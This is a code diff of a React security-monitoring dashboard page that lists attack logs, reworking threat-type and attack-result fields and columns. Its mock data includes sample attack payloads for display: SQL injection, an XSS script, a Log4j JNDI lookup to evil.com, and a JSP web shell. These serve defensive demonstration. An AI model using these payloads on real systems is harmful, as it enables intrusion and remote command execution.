@@ -1,7 +1,7 @@
 // 1. 引入
 import React, { useState, useEffect, useMemo, useCallback, useRef } from 'react';
-import { Card, Table, Button, Space, Form, Row, Col, Modal, message, Typography, Tag, Drawer, Input, InputNumber, Radio, Empty, Tabs } from 'antd';
-import { StarOutlined, StarFilled, SearchOutlined, ReloadOutlined, SaveOutlined, ExportOutlined, DeleteOutlined, PlusOutlined, MinusOutlined, FullscreenOutlined, FullscreenExitOutlined } from '@ant-design/icons';
+import { Card, Table, Button, Space, Form, Row, Col, Modal, message, Typography, Tag, Drawer, Input, InputNumber, Radio, Empty, Tabs, Tooltip } from 'antd';
+import { StarOutlined, StarFilled, SearchOutlined, ReloadOutlined, SaveOutlined, ExportOutlined, DeleteOutlined, PlusOutlined, MinusOutlined, FullscreenOutlined, FullscreenExitOutlined, QuestionCircleOutlined } from '@ant-design/icons';
 import dayjs from 'dayjs';
 import AttackTrendCard from '@/components/AttackTrendCard';
 import LabelSelect from '@/components/LabelSelect';
@@ -12,7 +12,7 @@ import AttackPathVisualization from '@/components/AttackPathVisualization';
 import { useAuthSimulation } from '@/contexts/AuthSimulationContext';
 import { ReactFlow, Background, Controls, ControlButton, Handle, Position, MarkerType, Node as FlowNode, Edge } from '@xyflow/react';
 import '@xyflow/react/dist/style.css';
-import { RiAedFill } from '@remixicon/react';
+import { RiAedFill, RiFocus2Line, RiProhibited2Line } from '@remixicon/react';
 
 // 攻击者画像样式
 const attackPortraitStyles = `
@@ -186,13 +186,13 @@ interface AttackLog {
     attackIp: string;        // 攻击IP
     location: string;        // 归属地
     targetIp: string;        // 被攻击IP
-    intelType: string;       // 威胁类型
+    intelTypes: string[];    // 威胁类型（可能有多个）
     threatLevel: string;     // 威胁等级
     action: string;          // 处理动作
-    alertLevel: '线索' | '事件';  // 告警分级
     intelSource: string;     // 命中情报源
     attackCount: number;     // 攻击次数
-    attackStatus?: '攻击成功' | '攻击失败';
+    successCount: number;    // 成功次数
+    attemptCount: number;    // 尝试次数
     tags?: string[];
     // 详情需要的额外字段
     targetPort?: string;
@@ -362,92 +362,92 @@ const generateMockData = (): AttackLog[] => {
             attackIp: getRandomIp(),
             location: getRandomItem(MOCK_DATA_CONFIG.locations),
             targetIp: `192.168.${getRandomNumber(0, 255)}.${getRandomNumber(0, 255)}`,
-            intelType: getRandomItem(MOCK_DATA_CONFIG.intelTypes),
+            intelTypes: Array.from({ length: getRandomNumber(1, 4) }, () => getRandomItem(MOCK_DATA_CONFIG.intelTypes)).filter((v, i, a) => a.indexOf(v) === i),
             threatLevel: getRandomItem(MOCK_DATA_CONFIG.threatLevels),
             action: getRandomItem(MOCK_DATA_CONFIG.actions),
-            alertLevel: getRandomItem(['线索', '事件']) as '线索' | '事件',
             intelSource: getRandomItem(MOCK_DATA_CONFIG.intelSources),
             attackCount: getRandomNumber(1, 500),  // 攻击次数
-            attackStatus: getRandomItem(['攻击成功', '攻击失败']) as '攻击成功' | '攻击失败',
+            successCount: getRandomNumber(0, 50),  // 成功次数
+            attemptCount: getRandomNumber(0, 50),  // 尝试次数
             tags: Array.from({ length: Math.floor(Math.random() * 10) + 5 }, () => getRandomItem(['挖矿', 'C2', '僵尸网络', '高危', '境外IP', '恶意软件', 'APT', '爬虫', '扫描器', '暴力破解', '漏洞利用', '后门', '特洛伊木马', '勒索软件', '间谍软件', 'DDoS', '网络钓鱼', '社交工程'])),
             // 详情需要的额外字段
             targetPort: String(getRandomNumber(0, 65535)),
             lastAttackUnit: maskOrganizationName(getRandomItem(organizations)),
             requestInfo: {
-            protocol: ['http', 'https'][Math.floor(Math.random() * 2)],
-            url: `example.com/api/endpoint/${Math.floor(Math.random() * 1000)}`,
-            dnsName: `subdomain${Math.floor(Math.random() * 100)}.example.com`,
-            method: ['GET', 'POST', 'PUT', 'DELETE'][Math.floor(Math.random() * 4)],
-            headers: {
-                'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36',
-                'Accept': 'application/json',
-                'Content-Type': 'application/json',
-                'X-Forwarded-For': getRandomIp(),
-                'Host': 'example.com',
-                'Connection': 'keep-alive',
-                'Accept-Encoding': 'gzip, deflate, br',
-                'Accept-Language': 'zh-CN,zh;q=0.9,en;q=0.8',
+                protocol: ['http', 'https'][Math.floor(Math.random() * 2)],
+                url: `example.com/api/endpoint/${Math.floor(Math.random() * 1000)}`,
+                dnsName: `subdomain${Math.floor(Math.random() * 100)}.example.com`,
+                method: ['GET', 'POST', 'PUT', 'DELETE'][Math.floor(Math.random() * 4)],
+                headers: {
+                    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36',
+                    'Accept': 'application/json',
+                    'Content-Type': 'application/json',
+                    'X-Forwarded-For': getRandomIp(),
+                    'Host': 'example.com',
+                    'Connection': 'keep-alive',
+                    'Accept-Encoding': 'gzip, deflate, br',
+                    'Accept-Language': 'zh-CN,zh;q=0.9,en;q=0.8',
+                },
+                body: (() => {
+                    const attackType = ['SQL注入', 'XSS攻击', '命令注入', 'WebShell'][Math.floor(Math.random() * 4)];
+                    const payloads: { [key: string]: { full: string; highlight: string } } = {
+                        'SQL注入': {
+                            full: `POST /api/user/login HTTP/1.1\nHost: ${getRandomIp()}\nContent-Type: application/x-www-form-urlencoded\n\nusername=admin' OR '1'='1&password=test`,
+                            highlight: `' OR '1'='1`
+                        },
+                        'XSS攻击': {
+                            full: `GET /search?q=<script>alert('XSS')</script> HTTP/1.1\nHost: ${getRandomIp()}\nUser-Agent: Mozilla/5.0`,
+                            highlight: `<script>alert('XSS')</script>`
+                        },
+                        '命令注入': {
+                            full: `POST /ui/sfpagent/vmware-log4j-jndi.jsp HTTP/1.1\nHost: ${getRandomIp()}\nContent-Type: application/x-www-form-urlencoded\n\ncmd=\${jndi:ldap://evil.com/exploit}`,
+                            highlight: `\${jndi:ldap://evil.com/exploit}`
+                        },
+                        'WebShell': {
+                            full: `POST /upload/file HTTP/1.1\nHost: ${getRandomIp()}\nContent-Type: multipart/form-data\n\nfilename="shell.jsp"\n<%Runtime.getRuntime().exec(request.getParameter("cmd"));%>`,
+                            highlight: `<%Runtime.getRuntime().exec(request.getParameter("cmd"));%>`
+                        }
+                    };
+                    const selectedPayload = payloads[attackType];
+                    return {
+                        payload: selectedPayload.full,
+                        highlight: selectedPayload.highlight,
+                        size: Math.floor(Math.random() * 1000) + 'bytes',
+                        type: attackType,
+                        timestamp: new Date().toISOString()
+                    };
+                })()
             },
-            body: (() => {
-                const attackType = ['SQL注入', 'XSS攻击', '命令注入', 'WebShell'][Math.floor(Math.random() * 4)];
-                const payloads: { [key: string]: { full: string; highlight: string } } = {
-                    'SQL注入': {
-                        full: `POST /api/user/login HTTP/1.1\nHost: ${getRandomIp()}\nContent-Type: application/x-www-form-urlencoded\n\nusername=admin' OR '1'='1&password=test`,
-                        highlight: `' OR '1'='1`
-                    },
-                    'XSS攻击': {
-                        full: `GET /search?q=<script>alert('XSS')</script> HTTP/1.1\nHost: ${getRandomIp()}\nUser-Agent: Mozilla/5.0`,
-                        highlight: `<script>alert('XSS')</script>`
-                    },
-                    '命令注入': {
-                        full: `POST /ui/sfpagent/vmware-log4j-jndi.jsp HTTP/1.1\nHost: ${getRandomIp()}\nContent-Type: application/x-www-form-urlencoded\n\ncmd=\${jndi:ldap://evil.com/exploit}`,
-                        highlight: `\${jndi:ldap://evil.com/exploit}`
-                    },
-                    'WebShell': {
-                        full: `POST /upload/file HTTP/1.1\nHost: ${getRandomIp()}\nContent-Type: multipart/form-data\n\nfilename="shell.jsp"\n<%Runtime.getRuntime().exec(request.getParameter("cmd"));%>`,
-                        highlight: `<%Runtime.getRuntime().exec(request.getParameter("cmd"));%>`
-                    }
-                };
-                const selectedPayload = payloads[attackType];
-                return {
-                    payload: selectedPayload.full,
-                    highlight: selectedPayload.highlight,
-                    size: Math.floor(Math.random() * 1000) + 'bytes',
-                    type: attackType,
-                    timestamp: new Date().toISOString()
-                };
-            })()
-        },
-        responseInfo: {
-            headers: {
-                'Content-Type': 'application/json',
-                'Server': 'nginx/1.18.0',
-                'Date': new Date().toUTCString(),
-                'Content-Length': String(Math.floor(Math.random() * 1000))
+            responseInfo: {
+                headers: {
+                    'Content-Type': 'application/json',
+                    'Server': 'nginx/1.18.0',
+                    'Date': new Date().toUTCString(),
+                    'Content-Length': String(Math.floor(Math.random() * 1000))
+                },
+                statusCode: [200, 400, 403, 404, 500][Math.floor(Math.random() * 5)],
+                body: {
+                    status: [200, 400, 403, 404, 500][Math.floor(Math.random() * 5)],
+                    message: ['Success', 'Bad Request', 'Forbidden', 'Not Found', 'Server Error'][Math.floor(Math.random() * 5)],
+                    data: 'Base64编码的响应内容...'
+                }
             },
-            statusCode: [200, 400, 403, 404, 500][Math.floor(Math.random() * 5)],
-            body: {
-                status: [200, 400, 403, 404, 500][Math.floor(Math.random() * 5)],
-                message: ['Success', 'Bad Request', 'Forbidden', 'Not Found', 'Server Error'][Math.floor(Math.random() * 5)],
-                data: 'Base64编码的响应内容...'
+            localVerification: {
+                ruleName: ['SQL注入检测', 'XSS攻击检测', '命令注入检测', 'WebShell检测'][Math.floor(Math.random() * 4)],
+                protocolNumber: '323-2',
+                protocolType: 'HTTPS',
+                attackType: ['SQL注入', 'XSS攻击', '命令注入', 'WebShell'][Math.floor(Math.random() * 4)],
+                malformedPacketLength: Math.floor(Math.random() * 1000),
+                attackFeatures: ['特征1：异常字符串', '特征2：恶意代码片段', '特征3：非法请求参数'][Math.floor(Math.random() * 3)],
+                aiDetection: Math.random() < 0.5 ? 'hit' : 'miss' as 'hit' | 'miss'
             }
-        },
-        localVerification: {
-            ruleName: ['SQL注入检测', 'XSS攻击检测', '命令注入检测', 'WebShell检测'][Math.floor(Math.random() * 4)],
-            protocolNumber: '323-2',
-            protocolType: 'HTTPS',
-            attackType: ['SQL注入', 'XSS攻击', '命令注入', 'WebShell'][Math.floor(Math.random() * 4)],
-            malformedPacketLength: Math.floor(Math.random() * 1000),
-            attackFeatures: ['特征1：异常字符串', '特征2：恶意代码片段', '特征3：非法请求参数'][Math.floor(Math.random() * 3)],
-            aiDetection: Math.random() < 0.5 ? 'hit' : 'miss' as 'hit' | 'miss'
-        }
-    };
+        };
     });
 };
 
 const FILTER_OPTIONS = {
     intelType: MOCK_DATA_CONFIG.intelTypes,
-    threatLevel: MOCK_DATA_CONFIG.threatLevels,
+    threatLevel: ['高', '中', '低'],
     action: MOCK_DATA_CONFIG.actions,
     alertLevel: ['全部', '线索', '事件'],
     intelSource: MOCK_DATA_CONFIG.intelSources,
@@ -496,6 +496,9 @@ const AttackLogs: React.FC = () => {
     const [duration, setDuration] = useState<number>(0);
     const [timeUnit, setTimeUnit] = useState<string>('hour');
     const prevDurationRef = useRef<number>(0);
+
+    // 威胁类型展开状态
+    const [expandedIntelTypes, setExpandedIntelTypes] = useState<Set<string>>(new Set());
 
     // 攻击者画像状态
     const [portraitExpandedNodes, setPortraitExpandedNodes] = useState<Set<string>>(new Set());
@@ -1060,7 +1063,7 @@ const AttackLogs: React.FC = () => {
         // 本次攻击展开：被攻击IP
         if (expandedNodes.has('current-attack')) {
             const targetIp = selectedLog?.targetIp || '未知IP';
-            const threatType = selectedLog?.intelType || '未知威胁类型';
+            const threatType = selectedLog?.intelTypes?.[0] || '未知威胁类型';
 
             nodes.push({
                 id: 'current-target-ip',
@@ -1512,7 +1515,7 @@ const AttackLogs: React.FC = () => {
                 sorter: (a: AttackLog, b: AttackLog) => dayjs(a.lastAttackTime).unix() - dayjs(b.lastAttackTime).unix(),
             },
             {
-                title: '告警分级',
+                title: '风险评级',
                 dataIndex: 'threatLevel',
                 width: 120,
                 sorter: (a: AttackLog, b: AttackLog) => {
@@ -1530,17 +1533,64 @@ const AttackLogs: React.FC = () => {
                 },
             },
             {
-                title: '告警分类',
-                dataIndex: 'alertLevel',
-                width: 100,
-                render: (text: string) => (
-                    <Tag color={text === '事件' ? 'volcano' : 'geekblue'} bordered={false}>{text}</Tag>
-                )
-            },
-            {
                 title: '威胁类型',
-                dataIndex: 'intelType',
-                width: 200,
+                dataIndex: 'intelTypes',
+                width: 240,
+                render: (types: string[], record: AttackLog) => {
+                    const isExpanded = expandedIntelTypes.has(record.key);
+                    const toggleExpand = (e: React.MouseEvent) => {
+                        e.stopPropagation();
+                        setExpandedIntelTypes(prev => {
+                            const newSet = new Set(prev);
+                            if (newSet.has(record.key)) {
+                                newSet.delete(record.key);
+                            } else {
+                                newSet.add(record.key);
+                            }
+                            return newSet;
+                        });
+                    };
+
+                    if (!types || types.length === 0) {
+                        return '-';
+                    }
+
+                    if (types.length === 1) {
+                        return <Tag color="geekblue" bordered={false}>{types[0]}</Tag>;
+                    }
+
+                    if (isExpanded) {
+                        return (
+                            <div style={{ display: 'flex', flexWrap: 'wrap', gap: '4px', alignItems: 'center' }}>
+                                {types.map((type, index) => (
+                                    <Tag key={index} color="geekblue" bordered={false}>{type}</Tag>
+                                ))}
+                                <Tag
+                                    color="geekblue"
+                                    bordered={false}
+                                    style={{ cursor: 'pointer' }}
+                                    onClick={toggleExpand}
+                                >
+                                    -
+                                </Tag>
+                            </div>
+                        );
+                    }
+
+                    return (
+                        <Space size={4}>
+                            <Tag color="geekblue" bordered={false}>{types[0]}</Tag>
+                            <Tag
+                                color="geekblue"
+                                bordered={false}
+                                style={{ cursor: 'pointer' }}
+                                onClick={toggleExpand}
+                            >
+                                +{types.length - 1}
+                            </Tag>
+                        </Space>
+                    );
+                }
             },
             {
                 title: '攻击IP',
@@ -1597,6 +1647,33 @@ const AttackLogs: React.FC = () => {
                 dataIndex: 'attackCount',
                 width: 100,
                 sorter: (a: AttackLog, b: AttackLog) => a.attackCount - b.attackCount,
+            },
+            {
+                title: (
+                    <Space size={4}>
+                        <span>攻击结果</span>
+                        <Tooltip title={
+                            <div>
+                                <div>成功：检测到攻击请求已获得预期响应，表明攻击目标已达成。</div>
+                                <div style={{ marginTop: 4 }}>尝试：检测到攻击请求但未发现明确的成功响应特征。</div>
+                            </div>
+                        }>
+                            <QuestionCircleOutlined style={{ color: 'rgba(0, 0, 0, 0.45)', cursor: 'pointer' }} />
+                        </Tooltip>
+                    </Space>
+                ),
+                dataIndex: 'successCount',
+                width: 240,
+                render: (_: number, record: AttackLog) => (
+                    <Space size={8}>
+                        <Tag color="magenta" bordered={false} icon={<RiFocus2Line size={14} style={{ verticalAlign: 'middle', marginRight: 4, marginTop: -1 }} />}>
+                            成功 {record.successCount}次
+                        </Tag>
+                        <Tag color="cyan" bordered={false} icon={<RiProhibited2Line size={14} style={{ verticalAlign: 'middle', marginRight: 4, marginTop: -1 }} />}>
+                            尝试 {record.attemptCount}次
+                        </Tag>
+                    </Space>
+                )
             },
             {
                 title: '命中情报源',
@@ -1910,20 +1987,10 @@ const AttackLogs: React.FC = () => {
                 <Col span={4}>
                     <Form.Item name="threatLevel" style={{ marginBottom: 0 }}>
                         <LabelSelect
-                            label="告警分级"
+                            label="风险评级"
                             allowClear
-                            placeholder="请选择告警分级"
+                            placeholder="请选择风险评级"
                             options={FILTER_OPTIONS.threatLevel.map(item => ({ label: item, value: item }))}
-                        />
-                    </Form.Item>
-                </Col>
-                <Col span={4}>
-                    <Form.Item name="alertLevel" style={{ marginBottom: 0 }}>
-                        <LabelSelect
-                            label="告警分类"
-                            allowClear
-                            placeholder="请选择告警分类"
-                            options={FILTER_OPTIONS.alertLevel.map(item => ({ label: item, value: item }))}
                         />
                     </Form.Item>
                 </Col>
@@ -2204,7 +2271,7 @@ const AttackLogs: React.FC = () => {
                             firstAttackTime: selectedLog?.firstAttackTime,
                         }}
                         deviceInfo={{
-                            intelType: selectedLog?.intelType || '',
+                            intelType: selectedLog?.intelTypes?.[0] || '',
                             intelSource: selectedLog?.intelSource || '',
                             lastAttackTime: selectedLog?.lastAttackTime,
                         }}
@@ -2215,6 +2282,8 @@ const AttackLogs: React.FC = () => {
                         threatLevel={selectedLog?.threatLevel || ''}
                         action={selectedLog?.action || ''}
                         alertLevel={selectedLog?.alertLevel || '线索'}
+                        successCount={selectedLog?.successCount || 0}
+                        attemptCount={selectedLog?.attemptCount || 0}
                         onAddToBlacklist={(ip) => {
                             setSelectedLog({ ...selectedLog, attackIp: ip });
                             setListType('black');
@@ -2276,7 +2345,7 @@ const AttackLogs: React.FC = () => {
                     items={[
                         {
                             key: 'evidenceChain',
-                            label: '攻击证据链',
+                            label: '关联分析',
                             children: (() => {
                                 const { nodes, edges } = getFlowData();
                                 return (
@@ -2325,26 +2394,29 @@ const AttackLogs: React.FC = () => {
                                     dataSource={[
                                         {
                                             key: '1',
+                                            threatLevel: selectedLog?.threatLevel || '高危',
+                                            intelType: selectedLog?.intelTypes?.[0] || 'SQL注入',
                                             alertTime: selectedLog?.lastAttackTime || '2025-01-22 14:23:45',
                                             targetPort: selectedLog?.targetPort || '8080',
-                                            attackResult: Math.random() > 0.5 ? '攻击成功' : '未知',
-                                            alertLevel: selectedLog?.alertLevel || '线索',
+                                            attackResult: '成功',
                                             action: Math.random() > 0.5 ? '阻断' : '监控',
                                         },
                                         {
                                             key: '2',
+                                            threatLevel: selectedLog?.threatLevel || '中危',
+                                            intelType: selectedLog?.intelTypes?.[1] || selectedLog?.intelTypes?.[0] || '命令注入',
                                             alertTime: dayjs(selectedLog?.lastAttackTime || new Date()).subtract(5, 'minute').format('YYYY-MM-DD HH:mm:ss'),
                                             targetPort: selectedLog?.targetPort || '8080',
-                                            attackResult: Math.random() > 0.5 ? '攻击成功' : '未知',
-                                            alertLevel: selectedLog?.alertLevel || '线索',
+                                            attackResult: '尝试',
                                             action: Math.random() > 0.5 ? '阻断' : '监控',
                                         },
                                         {
                                             key: '3',
+                                            threatLevel: selectedLog?.threatLevel || '低危',
+                                            intelType: selectedLog?.intelTypes?.[2] || selectedLog?.intelTypes?.[0] || 'XSS攻击',
                                             alertTime: dayjs(selectedLog?.lastAttackTime || new Date()).subtract(12, 'minute').format('YYYY-MM-DD HH:mm:ss'),
                                             targetPort: selectedLog?.targetPort || '8080',
-                                            attackResult: Math.random() > 0.5 ? '攻击成功' : '未知',
-                                            alertLevel: selectedLog?.alertLevel || '线索',
+                                            attackResult: '尝试',
                                             action: Math.random() > 0.5 ? '阻断' : '监控',
                                         },
                                     ]}
@@ -2357,13 +2429,27 @@ const AttackLogs: React.FC = () => {
                                             sorter: (a: any, b: any) => dayjs(a.alertTime).unix() - dayjs(b.alertTime).unix(),
                                         },
                                         {
-                                            title: '告警分类',
-                                            dataIndex: 'alertLevel',
-                                            key: 'alertLevel',
+                                            title: '威胁等级',
+                                            dataIndex: 'threatLevel',
+                                            key: 'threatLevel',
                                             width: 100,
+                                            render: (text: string) => {
+                                                const colorMap: { [key: string]: string } = {
+                                                    '高危': 'red',
+                                                    '中危': 'orange',
+                                                    '低危': 'green',
+                                                };
+                                                return <Tag color={colorMap[text] || 'green'} bordered={false}>{text}</Tag>;
+                                            },
+                                        },
+                                        {
+                                            title: '威胁类型',
+                                            dataIndex: 'intelType',
+                                            key: 'intelType',
+                                            width: 150,
                                             render: (text: string) => (
-                                                <Tag color={text === '事件' ? 'volcano' : 'geekblue'} bordered={false}>{text}</Tag>
-                                            )
+                                                <Tag color="geekblue" bordered={false}>{text}</Tag>
+                                            ),
                                         },
                                         {
                                             title: '被攻击端口',
@@ -2383,8 +2469,18 @@ const AttackLogs: React.FC = () => {
                                             key: 'attackResult',
                                             width: 120,
                                             render: (text: string) => {
-                                                const color = text === '攻击成功' ? 'red' : 'default';
-                                                return <Tag color={color} bordered={false}>{text}</Tag>;
+                                                if (text === '成功') {
+                                                    return (
+                                                        <Tag color="magenta" bordered={false} icon={<RiFocus2Line size={14} style={{ verticalAlign: 'middle', marginRight: 4, marginTop: -1 }} />}>
+                                                            {text}
+                                                        </Tag>
+                                                    );
+                                                }
+                                                return (
+                                                    <Tag color="cyan" bordered={false} icon={<RiProhibited2Line size={14} style={{ verticalAlign: 'middle', marginRight: 4, marginTop: -1 }} />}>
+                                                        {text}
+                                                    </Tag>
+                                                );
                                             },
                                         },
                                         ...(selectedPermissions.includes('pacp_retention') ? [{
@@ -2406,7 +2502,7 @@ const AttackLogs: React.FC = () => {
                                             <div style={{ padding: '16px' }}>
                                                 <Space direction="vertical" style={{ width: '100%' }} size="large">
                                                     <Card title="请求地址">
-                                                        <div style={{ display: 'flex', alignItems: 'center', gap: '8px'}}>
+                                                        <div style={{ display: 'flex', alignItems: 'center', gap: '8px' }}>
                                                             <Tag
                                                                 color={getProtocolColor(selectedLog?.requestInfo?.protocol || '')}
                                                                 bordered={false}
@@ -2527,7 +2623,7 @@ const AttackLogs: React.FC = () => {
                                                                     <div style={{ display: 'flex', gap: '8px' }}>
                                                                         <Typography.Text strong style={{ width: '80px', flexShrink: 0 }}>攻击危害：</Typography.Text>
                                                                         <Typography.Text>
-                                                                            {selectedLog.intelType}攻击可能导致系统安全风险，建议立即进行安全加固和漏洞修复。攻击者可能利用此漏洞获取敏感信息或控制系统权限。
+                                                                            {selectedLog.intelTypes?.[0]}攻击可能导致系统安全风险，建议立即进行安全加固和漏洞修复。攻击者可能利用此漏洞获取敏感信息或控制系统权限。
                                                                         </Typography.Text>
                                                                     </div>
                                                                     <div style={{ display: 'flex', gap: '8px' }}>
